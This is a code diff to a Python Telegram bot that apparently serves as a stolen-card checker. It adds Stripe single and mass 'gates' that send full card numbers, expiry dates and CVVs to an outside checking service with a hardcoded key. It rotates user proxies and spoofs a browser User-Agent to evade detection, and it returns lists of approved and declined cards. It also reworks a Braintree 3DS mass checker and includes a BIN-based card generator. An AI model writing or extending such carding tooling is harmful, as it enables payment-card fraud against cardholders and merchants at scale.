@@ -1,6 +1,7 @@
 import asyncio
 import re
 import time
+from urllib.parse import quote
 
 import requests
 from aiogram import Bot, Dispatcher, F
@@ -19,6 +20,10 @@ from config import (
 )
 
 dp = Dispatcher()
+
+STRIPE_API = "https://stapi-v9jc.onrender.com"
+STRIPE_KEY = "soenxnever"
+STRIPE_TIMEOUT = 60
 
 _BOLD_MAP = str.maketrans(
     "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789",
@@ -155,6 +160,63 @@ def _build_ui(card_str: str, r: dict) -> str:
         f"◉ {_b('Time')} ⌇ ({elapsed:.2f}) {_b('Seconds')}"
     )
 
+# ---------------- Stripe API (GET) ----------------
+def _stripe_sync(card: str, proxies: dict | None) -> dict:
+    t0 = time.time()
+    url = f"{STRIPE_API}/key={STRIPE_KEY}/cc={quote(card, safe='|')}"
+    try:
+        r = requests.get(
+            url,
+            proxies=proxies,
+            timeout=STRIPE_TIMEOUT,
+            headers={
+                "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/148.0.0.0 Safari/537.36",
+                "Accept": "application/json",
+            },
+        )
+        if r.status_code != 200:
+            return {"status": "error", "message": f"HTTP {r.status_code}", "raw": {}, "time": time.time() - t0}
+        try:
+            d = r.json()
+        except Exception:
+            return {"status": "error", "message": r.text[:120], "raw": {}, "time": time.time() - t0}
+        return {
+            "status": d.get("status", "error"),
+            "message": (d.get("raw") or {}).get("message", d.get("output", "")),
+            "raw": d.get("raw", {}),
+            "output": d.get("output", ""),
+            "time": time.time() - t0,
+        }
+    except requests.exceptions.ProxyError:
+        return {"status": "error", "message": "Proxy error", "raw": {}, "time": time.time() - t0}
+    except requests.exceptions.Timeout:
+        return {"status": "error", "message": "Timeout", "raw": {}, "time": time.time() - t0}
+    except Exception as e:
+        return {"status": "error", "message": str(e), "raw": {}, "time": time.time() - t0}
+
+async def stripe_check(card: str, proxies: dict | None) -> dict:
+    loop = asyncio.get_event_loop()
+    return await loop.run_in_executor(None, _stripe_sync, card, proxies)
+
+def _build_stripe_ui(card: str, r: dict) -> str:
+    st = (r.get("status") or "error").lower()
+    if st in ("approved", "success", "charged", "succeeded", "live"):
+        header = "『 𝑨𝑷𝑷𝑹𝑶𝑽𝑬𝑫 』 ✔️"
+    elif st in ("declined", "failed", "rejected", "dead"):
+        header = "『 𝑫𝑬𝑪𝑳𝑰𝑵𝑬𝑫 』 ✖"
+    else:
+        header = f"『 {_b(st.upper())} 』 ⚠️"
+    msg = r.get("message") or r.get("output") or "-"
+    elapsed = r.get("time", 0.0)
+    return (
+        f"{header}\n\n"
+        f"➤ {_b('Card')} ⌇ <code>{card}</code>\n"
+        f"➤ {_b('Gateway')} ⌇ Stripe $5\n"
+        f"➤ {_b('Response')} ⌇ {_b(str(msg))}\n"
+        f"➤ {_b('Status')} ⌇ {st}\n\n"
+        f"◉ {_b('Time')} ⌇ ({elapsed:.2f}) {_b('Seconds')}"
+    )
+
 async def _guard(msg: Message) -> bool:
     uid = msg.from_user.id
     if storage.is_banned(uid) and not storage.is_admin(uid, ADMIN_ID):
@@ -169,10 +231,16 @@ async def cmd_start(msg: Message):
         f"<b>GATES</b>\n"
         f"• Braintree 3DS Authentication\n"
         f"Command: <code>/vbv</code>\n"
-        f"Usage: <code>/vbv 444...|3..|3..3...</code>\n\n"
+        f"Usage: <code>/vbv 444...|3..|3..3...</code>\n"
+        f"• Stripe $5\n"
+        f"Command: <code>/st</code>\n"
+        f"Usage: <code>/st 444...|3..|3..3...</code>\n\n"
         f"<b>MASS GATES</b>\n"
-        f"• Mass Processing\n"
+        f"• Mass Processing 3Ds\n"
         f"Command: <code>/mvbv</code>\n"
+        f"Usage: Upload <code>.txt</code> file or send text containing Cards\n"
+        f"• Mass Processing 3Ds\n"
+        f"Command: <code>/mst</code>\n"
         f"Usage: Upload <code>.txt</code> file or send text containing Cards\n\n"
         f"<b>TOOLS</b>\n"
         f"• <code>/gen</code> — Generate Test Data\n"
@@ -212,6 +280,7 @@ async def cmd_ping(msg: Message):
         parse_mode=ParseMode.HTML,
     )
 
+# ---------------- /vbv ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]vbv(\s|$)"))
 async def cmd_vbv(msg: Message):
     if not await _guard(msg):
@@ -289,6 +358,77 @@ async def cmd_vbv(msg: Message):
     finally:
         storage.PROCESSING.discard(uid)
 
+# ---------------- /st (Stripe single) ----------------
+@dp.message(F.text, F.text.regexp(r"^[/.]st(\s|$)"))
+async def cmd_st(msg: Message):
+    if not await _guard(msg):
+        return
+    uid = msg.from_user.id
+    admin = storage.is_admin(uid, ADMIN_ID)
+    if uid in storage.PROCESSING:
+        await msg.reply("⚠️ Your card is processing right now, please wait.")
+        return
+    source_text = msg.text or ""
+    if msg.reply_to_message and msg.reply_to_message.text:
+        source_text = msg.reply_to_message.text
+    card = extract_card(source_text)
+    if not card:
+        await msg.reply(
+            "❌ Card number is invalid.\nUsage: <code>/st 4111...|12|27|123</code>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+    allowed, wait_s = storage.can_single(uid, admin)
+    if not allowed:
+        if wait_s > 0:
+            await msg.reply(f"Do Not Honour : wait {wait_s}s to use another command")
+        else:
+            await msg.reply("❌ Hourly limit reached. Use /stats to see usage.")
+        return
+    storage.PROCESSING.add(uid)
+    storage.clear_cancel(uid)
+    try:
+        proc = await msg.reply("Processing Please wait...\n[1/2] Val***te***...")
+        if not _luhn_valid(card):
+            await proc.edit_text(
+                "『 𝑰𝑵𝑽𝑨𝑳𝑰𝑫 』 ✖\n\n"
+                f"➤ {_b('Card')} ⌇ <code>{card}</code>\n"
+                f"➤ {_b('Response')} ⌇ Card number is invalid",
+                parse_mode=ParseMode.HTML,
+            )
+            return
+        storage.mark_single(uid)
+        await proc.edit_text("Processing Please wait...\n[2/2] Stripe $5...")
+        pdict = px.build_proxies_dict(uid)
+        r = await stripe_check(card, pdict)
+        await proc.edit_text(_build_stripe_ui(card, r), parse_mode=ParseMode.HTML)
+    finally:
+        storage.PROCESSING.discard(uid)
+
+# ---------------- helper: collect cards from message ----------------
+async def _collect_cards(msg: Message) -> list[str]:
+    cards = []
+    if msg.reply_to_message:
+        rt = msg.reply_to_message
+        if rt.text:
+            cards = extract_cards(rt.text)
+        elif rt.document:
+            doc = rt.document
+            if (doc.file_name or "").lower().endswith(".txt"):
+                file = await msg.bot.get_file(doc.file_id)
+                buf = await msg.bot.download_file(file.file_path)
+                cards = extract_cards(buf.decode("utf-8", errors="ignore"))
+    if not cards and msg.document:
+        doc = msg.document
+        if (doc.file_name or "").lower().endswith(".txt"):
+            file = await msg.bot.get_file(doc.file_id)
+            buf = await msg.bot.download_file(file.file_path)
+            cards = extract_cards(buf.decode("utf-8", errors="ignore"))
+    if not cards:
+        cards = extract_cards(msg.text or "")
+    return cards
+
+# ---------------- /mvbv (Braintree mass) ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]mvbv(\s|$)"))
 async def cmd_mvbv(msg: Message):
     if not await _guard(msg):
@@ -298,29 +438,15 @@ async def cmd_mvbv(msg: Message):
     if uid in storage.PROCESSING:
         await msg.reply("⚠️ You already have an operation running. Use /cancel to stop it.")
         return
-    cards = []
-    if msg.reply_to_message:
-        if msg.reply_to_message.text:
-            cards = extract_cards(msg.reply_to_message.text)
-        elif msg.reply_to_message.document:
-            doc = msg.reply_to_message.document
-            if (doc.file_name or "").lower().endswith(".txt"):
-                file = await msg.bot.get_file(doc.file_id)
-                buf = await msg.bot.download_file(file.file_path)
-                cards = extract_cards(buf.decode("utf-8", errors="ignore"))
-    if not cards:
-        cards = extract_cards(msg.text or "")
+    cards = await _collect_cards(msg)
     if not cards:
         await msg.reply(
-            "❌ No cards found.\n"
-            "Reply to a <code>.txt</code> file or send text with cards in format <code>cc|mm|yy|cvv</code>.",
+            "❌ No cards found.\nReply to a <code>.txt</code> file or send text with cards.",
             parse_mode=ParseMode.HTML,
         )
         return
     if MASS_MAX_CARDS > 0 and len(cards) > MASS_MAX_CARDS and not admin:
-        await msg.reply(
-            f"⚠️ First {MASS_MAX_CARDS} cards checking. Remaining {len(cards)-MASS_MAX_CARDS} ignored."
-        )
+        await msg.reply(f"⚠️ First {MASS_MAX_CARDS} cards checking. Remaining ignored.")
         cards = cards[:MASS_MAX_CARDS]
     allowed, rem = storage.can_mass(uid, admin, len(cards))
     if not allowed:
@@ -335,14 +461,22 @@ async def cmd_mvbv(msg: Message):
         if not auth:
             await proc.edit_text("『 𝑺𝑰𝑻𝑬 𝑫𝑬𝑨𝑫 』 ⚠️\nSite is dead — contact admin to renew fast.")
             return
-
-        pdict = px.build_proxies_dict(uid)
-        use_threads = bool(pdict)
-        max_workers = 10 if use_threads else 1
+        user_proxies = px.get_proxies(uid)
+        use_threads = bool(user_proxies)
+        if admin:
+            max_workers = max(1, len(user_proxies) * 2) if user_proxies else 1
+        else:
+            max_workers = 2 if user_proxies else 1
         sem = asyncio.Semaphore(max_workers)
         done_count = 0
 
-        async def check_one(card):
+        def make_proxies(idx):
+            if not user_proxies:
+                return None
+            p = user_proxies[idx % len(user_proxies)]
+            return {"http": p["url"], "https": p["url"]}
+
+        async def check_one(idx, card):
             nonlocal done_count
             async with sem:
                 if storage.is_cancelled(uid):
@@ -355,6 +489,7 @@ async def cmd_mvbv(msg: Message):
                     "Accept": "text/html,application/xhtml+xml",
                     "Accept-Language": "en-GB,en;q=0.9",
                 })
+                pdict = make_proxies(idx)
                 if pdict:
                     sess.proxies.update(pdict)
                 try:
@@ -367,45 +502,30 @@ async def cmd_mvbv(msg: Message):
                 done_count += 1
                 try:
                     await proc.edit_text(
-                        f"Processing mass — {done_count}/{len(cards)} done\n"
-                        f"Threads: {max_workers}"
+                        f"Processing mass — {done_count}/{len(cards)} done\nThreads: {max_workers}"
                     )
                 except Exception:
                     pass
                 return (card, code)
 
-        results = await asyncio.gather(*[check_one(c) for c in cards])
-
-        approved = []
-        declined = []
+        results = await asyncio.gather(*[check_one(i, c) for i, c in enumerate(cards)])
+        approved, declined = [], []
         for card, code in results:
             if code == "authenticate_successful":
                 approved.append((card, code))
             else:
                 declined.append((card, code))
-
         storage.mark_mass(uid, len(cards))
         elapsed_total = time.time() - t_start
         avg = elapsed_total / len(cards) if cards else 0
-
         approved_txt = "\n".join(f"{c}\n{m} | {BRAND_NAME}" for c, m in approved) or "No approved cards"
         declined_txt = "\n".join(f"{c}\n{m} | {BRAND_NAME}" for c, m in declined) or "No declined cards"
-        await msg.reply_document(
-            BufferedInputFile(approved_txt.encode(), filename="3ds approved.txt"),
-            caption=f"✅ Approved: {len(approved)}",
-        )
-        await msg.reply_document(
-            BufferedInputFile(declined_txt.encode(), filename="3ds Decline.txt"),
-            caption=f"❌ Declined: {len(declined)}",
-        )
-
+        await msg.reply_document(BufferedInputFile(approved_txt.encode(), filename="3ds approved.txt"), caption=f"✅ Approved: {len(approved)}")
+        await msg.reply_document(BufferedInputFile(declined_txt.encode(), filename="3ds Decline.txt"), caption=f"❌ Declined: {len(declined)}")
         approved_lines = "\n".join(f"┃ ◇ <code>{c}</code> ⌇ {m}" for c, m in approved[:10]) or "┃ ◇ None"
-        if len(approved) > 10:
-            approved_lines += "\n┃ ◇ ..."
+        if len(approved) > 10: approved_lines += "\n┃ ◇ ..."
         declined_lines = "\n".join(f"┃ ◇ <code>{c}</code> ⌇ {m}" for c, m in declined[:10]) or "┃ ◇ None"
-        if len(declined) > 10:
-            declined_lines += "\n┃ ◇ ..."
-
+        if len(declined) > 10: declined_lines += "\n┃ ◇ ..."
         summary = (
             "『 𝑴𝑨𝑺𝑺 𝑹𝑬𝑺𝑼𝑳𝑻 』 📊\n\n"
             f"➤ {_b('Total')} ⌇ {len(cards)}\n"
@@ -416,12 +536,8 @@ async def cmd_mvbv(msg: Message):
             f"➤ {_b('Time')} ⌇ {elapsed_total:.2f}s\n"
             f"➤ {_b('Avg / card')} ⌇ {avg:.2f}s\n"
             f"➤ {_b('Checked by')} ⌇ <a href='tg://user?id={uid}'>{msg.from_user.first_name}</a>\n\n"
-            f"╭━━「 {_b('APPROVED')} 」\n"
-            f"{approved_lines}\n"
-            f"╰━━━━━━━━\n\n"
-            f"╭━━「 {_b('DECLINED')} 」\n"
-            f"{declined_lines}\n"
-            f"╰━━━━━━━━"
+            f"╭━━「 {_b('APPROVED')} 」\n{approved_lines}\n╰━━━━━━━━\n\n"
+            f"╭━━「 {_b('DECLINED')} 」\n{declined_lines}\n╰━━━━━━━━"
         )
         await msg.reply(summary, parse_mode=ParseMode.HTML)
         await proc.delete()
@@ -429,6 +545,106 @@ async def cmd_mvbv(msg: Message):
         storage.PROCESSING.discard(uid)
         storage.clear_cancel(uid)
 
+# ---------------- /mst (Stripe mass) ----------------
+@dp.message(F.text, F.text.regexp(r"^[/.]mst(\s|$)"))
+async def cmd_mst(msg: Message):
+    if not await _guard(msg):
+        return
+    uid = msg.from_user.id
+    admin = storage.is_admin(uid, ADMIN_ID)
+    if uid in storage.PROCESSING:
+        await msg.reply("⚠️ You already have an operation running. Use /cancel to stop it.")
+        return
+    cards = await _collect_cards(msg)
+    if not cards:
+        await msg.reply(
+            "❌ No cards found.\nReply to a <code>.txt</code> file or send text with cards.",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+    if MASS_MAX_CARDS > 0 and len(cards) > MASS_MAX_CARDS and not admin:
+        await msg.reply(f"⚠️ First {MASS_MAX_CARDS} cards checking. Remaining ignored.")
+        cards = cards[:MASS_MAX_CARDS]
+    allowed, rem = storage.can_mass(uid, admin, len(cards))
+    if not allowed:
+        await msg.reply(f"❌ Hourly mass limit reached. Remaining: {rem} cards/hour.")
+        return
+    storage.PROCESSING.add(uid)
+    storage.clear_cancel(uid)
+    t_start = time.time()
+    try:
+        proc = await msg.reply(f"Processing Stripe mass — {len(cards)} cards...")
+        user_proxies = px.get_proxies(uid)
+        if admin:
+            max_workers = max(1, len(user_proxies) * 2) if user_proxies else 1
+        else:
+            max_workers = 2 if user_proxies else 1
+        sem = asyncio.Semaphore(max_workers)
+        done_count = 0
+
+        def make_proxies(idx):
+            if not user_proxies:
+                return None
+            p = user_proxies[idx % len(user_proxies)]
+            return {"http": p["url"], "https": p["url"]}
+
+        async def check_one(idx, card):
+            nonlocal done_count
+            async with sem:
+                if storage.is_cancelled(uid):
+                    return (card, "cancelled")
+                if not _luhn_valid(card):
+                    return (card, "invalid_luhn")
+                r = await stripe_check(card, make_proxies(idx))
+                done_count += 1
+                try:
+                    await proc.edit_text(
+                        f"Processing Stripe mass — {done_count}/{len(cards)} done\nThreads: {max_workers}"
+                    )
+                except Exception:
+                    pass
+                return (card, r)
+
+        results = await asyncio.gather(*[check_one(i, c) for i, c in enumerate(cards)])
+        approved, declined = [], []
+        for card, r in results:
+            st = (r.get("status") or "error").lower()
+            msg_code = r.get("message") or r.get("output") or st
+            if st in ("approved", "success", "charged", "succeeded", "live"):
+                approved.append((card, msg_code))
+            else:
+                declined.append((card, msg_code))
+        storage.mark_mass(uid, len(cards))
+        elapsed_total = time.time() - t_start
+        avg = elapsed_total / len(cards) if cards else 0
+        approved_txt = "\n".join(f"{c}\n{m} | {BRAND_NAME}" for c, m in approved) or "No approved cards"
+        declined_txt = "\n".join(f"{c}\n{m} | {BRAND_NAME}" for c, m in declined) or "No declined cards"
+        await msg.reply_document(BufferedInputFile(approved_txt.encode(), filename="stripe approved.txt"), caption=f"✅ Approved: {len(approved)}")
+        await msg.reply_document(BufferedInputFile(declined_txt.encode(), filename="stripe Decline.txt"), caption=f"❌ Declined: {len(declined)}")
+        approved_lines = "\n".join(f"┃ ◇ <code>{c}</code> ⌇ {m}" for c, m in approved[:10]) or "┃ ◇ None"
+        if len(approved) > 10: approved_lines += "\n┃ ◇ ..."
+        declined_lines = "\n".join(f"┃ ◇ <code>{c}</code> ⌇ {m}" for c, m in declined[:10]) or "┃ ◇ None"
+        if len(declined) > 10: declined_lines += "\n┃ ◇ ..."
+        summary = (
+            "『 𝑺𝑻𝑹𝑰𝑷𝑬 𝑴𝑨𝑺𝑺 𝑹𝑬𝑺𝑼𝑳𝑻 』 📊\n\n"
+            f"➤ {_b('Total')} ⌇ {len(cards)}\n"
+            f"➤ {_b('Approved')} ⌇ {len(approved)}\n"
+            f"➤ {_b('Declined')} ⌇ {len(declined)}\n"
+            f"➤ {_b('Gateway')} ⌇ Stripe $5\n"
+            f"➤ {_b('Threads')} ⌇ {max_workers}\n"
+            f"➤ {_b('Time')} ⌇ {elapsed_total:.2f}s\n"
+            f"➤ {_b('Avg / card')} ⌇ {avg:.2f}s\n"
+            f"➤ {_b('Checked by')} ⌇ <a href='tg://user?id={uid}'>{msg.from_user.first_name}</a>\n\n"
+            f"╭━━「 {_b('APPROVED')} 」\n{approved_lines}\n╰━━━━━━━━\n\n"
+            f"╭━━「 {_b('DECLINED')} 」\n{declined_lines}\n╰━━━━━━━━"
+        )
+        await msg.reply(summary, parse_mode=ParseMode.HTML)
+        await proc.delete()
+    finally:
+        storage.PROCESSING.discard(uid)
+        storage.clear_cancel(uid)
+
+# ---------------- /cancel ----------------
 @dp.message(Command("cancel"))
 async def cmd_cancel(msg: Message):
     uid = msg.from_user.id
@@ -438,6 +654,7 @@ async def cmd_cancel(msg: Message):
     else:
         await msg.reply("No active operation to cancel.")
 
+# ---------------- /gen ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]gen(\s|$)"))
 async def cmd_gen(msg: Message):
     if not await _guard(msg):
@@ -445,11 +662,7 @@ async def cmd_gen(msg: Message):
     parts = (msg.text or "").split(maxsplit=2)
     if len(parts) < 2:
         await msg.reply(
-            "Usage:\n"
-            "<code>/gen 443476</code>\n"
-            "<code>/gen 443476|01|2029</code>\n"
-            "<code>/gen 443476|01|2029|123</code>\n"
-            "<code>/gen 443476 20</code> (amount)",
+            "Usage:\n<code>/gen 443476</code>\n<code>/gen 443476|01|2029</code>\n<code>/gen 443476|01|2029|123</code>\n<code>/gen 443476 20</code>",
             parse_mode=ParseMode.HTML,
         )
         return
@@ -460,10 +673,8 @@ async def cmd_gen(msg: Message):
     cvv = spec[3] if len(spec) > 3 else None
     amount = 10
     if len(parts) > 2:
-        try:
-            amount = int(parts[2])
-        except ValueError:
-            pass
+        try: amount = int(parts[2])
+        except ValueError: pass
     if len(bin_str) < 6:
         await msg.reply("❌ BIN must be at least 6 digits.")
         return
@@ -487,6 +698,7 @@ async def cmd_gen(msg: Message):
     )
     await msg.reply(text, parse_mode=ParseMode.HTML)
 
+# ---------------- /bin ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]bin(\s|$)"))
 async def cmd_bin(msg: Message):
     if not await _guard(msg):
@@ -513,6 +725,7 @@ async def cmd_bin(msg: Message):
     )
     await msg.reply(text, parse_mode=ParseMode.HTML)
 
+# ---------------- /proxy ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]proxy(\s|$)"))
 async def cmd_proxy(msg: Message):
     if not await _guard(msg):
@@ -521,20 +734,18 @@ async def cmd_proxy(msg: Message):
     parts = (msg.text or "").split(maxsplit=1)
     if len(parts) < 2:
         await msg.reply(
-            "Proxy Configuration\n\n"
-            "Please enter your proxy details in one of the following formats:\n\n"
-            "<code>host:port</code>\n\n"
-            "<code>host:port:user:pass</code>",
+            "Proxy Configuration\n\nPlease enter your proxy details in one of the following formats:\n\n<code>host:port</code>\n\n<code>host:port:user:pass</code>",
             parse_mode=ParseMode.HTML,
         )
         return
     raw = parts[1].strip()
     p = px.parse_proxy(raw)
     if not p:
-        await msg.reply(
-            "❌ Invalid format. Use <code>host:port</code> or <code>host:port:user:pass</code>",
-            parse_mode=ParseMode.HTML,
-        )
+        await msg.reply("❌ Invalid format. Use <code>host:port</code> or <code>host:port:user:pass</code>", parse_mode=ParseMode.HTML)
+        return
+    # duplicate check
+    if any(x["raw"] == p["raw"] for x in px.get_proxies(uid)):
+        await msg.reply("⚠️ This proxy is already saved in your configuration.")
         return
     status_msg = await msg.reply(
         f"Testing Proxy... Please wait!\n\nProxy: <code>{px.mask_proxy(p)}</code>",
@@ -573,6 +784,7 @@ async def cmd_proxy(msg: Message):
             parse_mode=ParseMode.HTML,
         )
 
+# ---------------- /proxyfile ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]proxyfile(\s|$)"))
 async def cmd_proxyfile(msg: Message):
     if not await _guard(msg):
@@ -582,10 +794,7 @@ async def cmd_proxyfile(msg: Message):
     if msg.reply_to_message and msg.reply_to_message.document:
         doc = msg.reply_to_message.document
     if not doc or not (doc.file_name or "").lower().endswith(".txt"):
-        await msg.reply(
-            "Reply to a <code>.txt</code> file with proxies (one per line).",
-            parse_mode=ParseMode.HTML,
-        )
+        await msg.reply("Reply to a <code>.txt</code> file with proxies (one per line).", parse_mode=ParseMode.HTML)
         return
     file = await msg.bot.get_file(doc.file_id)
     buf = await msg.bot.download_file(file.file_path)
@@ -601,6 +810,9 @@ async def cmd_proxyfile(msg: Message):
         if not p:
             failed += 1
             continue
+        if any(x["raw"] == p["raw"] for x in px.get_proxies(uid)):
+            failed += 1
+            continue
         res = await px.test_proxy(p)
         if res["ok"]:
             px.add_proxy(uid, p)
@@ -610,6 +822,7 @@ async def cmd_proxyfile(msg: Message):
         await proc.edit_text(f"Testing proxies... {i}/{len(lines)}\n✅ {added}  ❌ {failed}")
     await proc.edit_text(f"✅ Done. Added: {added}, Failed: {failed}")
 
+# ---------------- /myproxy ----------------
 @dp.message(Command("myproxy"))
 async def cmd_myproxy(msg: Message):
     if not await _guard(msg):
@@ -625,6 +838,7 @@ async def cmd_myproxy(msg: Message):
         caption=f"📦 Your proxies: {len(lst)}",
     )
 
+# ---------------- /remove ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]remove(\s|$)"))
 async def cmd_remove(msg: Message):
     if not await _guard(msg):
@@ -636,12 +850,11 @@ async def cmd_remove(msg: Message):
         return
     raw = parts[1].strip()
     if px.remove_proxy(uid, raw):
-        await msg.reply(
-            "✅ Proxy Removed Successfully!\n\nYour saved proxy has been removed from your configuration."
-        )
+        await msg.reply("✅ Proxy Removed Successfully!\n\nYour saved proxy has been removed from your configuration.")
     else:
         await msg.reply("❌ Proxy not found in your configuration.")
 
+# ---------------- /remall ----------------
 @dp.message(Command("remall"))
 async def cmd_remall(msg: Message):
     if not await _guard(msg):
@@ -650,6 +863,7 @@ async def cmd_remall(msg: Message):
     n = px.remove_all(uid)
     await msg.reply(f"✅ Removed all saved proxies. ({n} removed)")
 
+# ---------------- /myinfo ----------------
 @dp.message(Command("myinfo"))
 async def cmd_myinfo(msg: Message):
     if not await _guard(msg):
@@ -670,6 +884,7 @@ async def cmd_myinfo(msg: Message):
     )
     await msg.reply(text, parse_mode=ParseMode.HTML)
 
+# ---------------- /stats ----------------
 @dp.message(Command("stats"))
 async def cmd_stats(msg: Message):
     if not await _guard(msg):
@@ -690,82 +905,69 @@ async def cmd_stats(msg: Message):
     )
     await msg.reply(text, parse_mode=ParseMode.HTML)
 
+# ---------------- admin ----------------
 @dp.message(F.text, F.text.regexp(r"^[/.]ban(\s|$)"))
 async def cmd_ban(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     parts = (msg.text or "").split()
     if len(parts) < 2 or not parts[1].isdigit():
-        await msg.reply("Usage: <code>/ban userid</code>", parse_mode=ParseMode.HTML)
-        return
+        await msg.reply("Usage: <code>/ban userid</code>", parse_mode=ParseMode.HTML); return
     storage.ban_user(int(parts[1]))
     await msg.reply(f"✅ User <code>{parts[1]}</code> banned.", parse_mode=ParseMode.HTML)
 
 @dp.message(F.text, F.text.regexp(r"^[/.]unban(\s|$)"))
 async def cmd_unban(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     parts = (msg.text or "").split()
     if len(parts) < 2 or not parts[1].isdigit():
-        await msg.reply("Usage: <code>/unban userid</code>", parse_mode=ParseMode.HTML)
-        return
+        await msg.reply("Usage: <code>/unban userid</code>", parse_mode=ParseMode.HTML); return
     storage.unban_user(int(parts[1]))
     await msg.reply(f"✅ User <code>{parts[1]}</code> unbanned.", parse_mode=ParseMode.HTML)
 
 @dp.message(F.text, F.text.regexp(r"^[/.]reset(\s|$)"))
 async def cmd_reset(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     parts = (msg.text or "").split()
     if len(parts) < 2 or not parts[1].isdigit():
-        await msg.reply("Usage: <code>/reset userid</code>", parse_mode=ParseMode.HTML)
-        return
+        await msg.reply("Usage: <code>/reset userid</code>", parse_mode=ParseMode.HTML); return
     storage.reset_user(int(parts[1]))
     await msg.reply(f"✅ User <code>{parts[1]}</code> limits reset.", parse_mode=ParseMode.HTML)
 
 @dp.message(F.text, F.text.regexp(r"^[/.]increase(\s|$)"))
 async def cmd_increase(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     parts = (msg.text or "").split()
     if len(parts) < 3 or not parts[1].isdigit() or not parts[2].lstrip("-").isdigit():
-        await msg.reply("Usage: <code>/increase userid number</code>", parse_mode=ParseMode.HTML)
-        return
+        await msg.reply("Usage: <code>/increase userid number</code>", parse_mode=ParseMode.HTML); return
     storage.increase_limit(int(parts[1]), int(parts[2]))
     await msg.reply(f"✅ User <code>{parts[1]}</code> limit increased by {parts[2]}.", parse_mode=ParseMode.HTML)
 
 @dp.message(Command("adminlist"))
 async def cmd_adminlist(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     banned = [u for u, d in storage.BANS.items() if d.get("banned")]
     await msg.reply(
-        f"『 𝑨𝑫𝑴𝑰𝑵 𝑳𝑰𝑺𝑻 』\n\n"
-        f"➤ Admin ID: <code>{ADMIN_ID}</code>\n"
-        f"➤ Banned users: <code>{len(banned)}</code>",
+        f"『 𝑨𝑫𝑴𝑰𝑵 𝑳𝑰𝑺𝑻 』\n\n➤ Admin ID: <code>{ADMIN_ID}</code>\n➤ Banned users: <code>{len(banned)}</code>",
         parse_mode=ParseMode.HTML,
     )
 
 @dp.message(Command("broadcast"))
 async def cmd_broadcast(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     parts = (msg.text or "").split(maxsplit=1)
     if len(parts) < 2:
-        await msg.reply("Usage: <code>/broadcast message</code>", parse_mode=ParseMode.HTML)
-        return
+        await msg.reply("Usage: <code>/broadcast message</code>", parse_mode=ParseMode.HTML); return
     text = parts[1]
     sent = failed = 0
     for uid in list(storage.STATS.keys()):
         try:
-            await msg.bot.send_message(uid, text)
-            sent += 1
+            await msg.bot.send_message(uid, text); sent += 1
         except Exception:
             failed += 1
     await msg.reply(f"✅ Broadcast done. Sent: {sent}, Failed: {failed}")
@@ -773,18 +975,15 @@ async def cmd_broadcast(msg: Message):
 @dp.message(Command("proxyall"))
 async def cmd_proxyall(msg: Message):
     if not storage.is_admin(msg.from_user.id, ADMIN_ID):
-        await msg.reply("❌ Unauthorized.")
-        return
+        await msg.reply("❌ Unauthorized."); return
     lines = []
     for uid, lst in storage.PROXIES.items():
-        if not lst:
-            continue
+        if not lst: continue
         lines.append(f"# User {uid}")
         for p in lst:
             lines.append(p["raw"])
     if not lines:
-        await msg.reply("No proxies saved by any user.")
-        return
+        await msg.reply("No proxies saved by any user."); return
     content = "\n".join(lines)
     await msg.reply_document(
         BufferedInputFile(content.encode(), filename="all_proxies.txt"),
@@ -798,11 +997,11 @@ async def on_document(msg: Message):
     name = (msg.document.file_name or "").lower()
     if name.endswith(".txt"):
         await msg.reply(
-            "📎 Reply this file with <code>/mvbv</code> to mass check, or <code>/proxyfile</code> to import proxies.",
+            "📎 Reply this file with <code>/mvbv</code> (Braintree) or <code>/mst</code> (Stripe) to mass check, or <code>/proxyfile</code> to import proxies.",
             parse_mode=ParseMode.HTML,
         )
     else:
-        await msg.reply("❌ Unsupported file. Send cards as text or reply a .txt with /mvbv.")
+        await msg.reply("❌ Unsupported file. Send cards as text or reply a .txt with /mvbv or /mst.")
 
 async def main():
     bot = Bot(token=BOT_TOKEN, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
